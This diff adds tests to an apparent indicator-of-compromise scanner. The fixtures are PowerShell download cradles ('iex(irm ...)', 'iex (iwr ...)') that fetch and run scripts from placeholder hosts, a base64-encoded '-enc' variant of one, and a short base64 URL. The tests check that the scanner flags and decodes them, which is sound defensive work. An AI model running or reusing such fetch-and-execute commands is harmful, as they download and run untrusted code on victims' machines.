@@ -246,3 +246,27 @@ test('iocs: valid base58check BTC address is extracted', () => {
   assert.ok(iocsFor(`const a = '${p2pkh}';`).some(x => x.type === 'btc-address' && x.value === p2pkh));
   assert.ok(iocsFor(`const a = '${p2sh}';`).some(x => x.type === 'btc-address' && x.value === p2sh));
 });
+
+test('iocs: iex(irm ...) download cradle is a suspicious command', () => {
+  const i = iocsFor("const s = 'iex(irm https://stage.example/a.ps1)';");
+  assert.ok(i.some(x => x.type === 'suspicious-command'));
+  const j = iocsFor("const s = 'iex (iwr https://stage.example/b)';");
+  assert.ok(j.some(x => x.type === 'suspicious-command'));
+});
+
+test('iocs: PowerShell -enc payload is decoded as UTF-16LE and rescanned', () => {
+  const inner = 'iex (irm https://enc.example/p)';
+  const b64 = Buffer.from(inner, 'utf16le').toString('base64');
+  const i = iocsFor(`run('powershell -enc ${b64}')`);
+  assert.ok(i.some(x => x.type === 'url' && x.value === 'https://enc.example/p'),
+    `expected URL decoded from UTF-16LE -enc, got: ${i.map(x => x.type + ':' + x.value).join(', ')}`);
+});
+
+test('iocs: short padded base64 blob is recorded and decoded', () => {
+  // 20-char URL -> 28-char padded base64 (under the 80-char blob threshold).
+  const b64 = Buffer.from('http://short.bad/pwn').toString('base64');
+  assert.ok(b64.length < 80 && b64.endsWith('='), `fixture should be short+padded: ${b64}`);
+  const i = iocsFor(`const x = '${b64}';`);
+  assert.ok(i.some(x => x.type === 'base64' && x.value === b64), 'short blob recorded');
+  assert.ok(i.some(x => x.type === 'url' && x.value === 'http://short.bad/pwn'), 'nested URL recovered');
+});
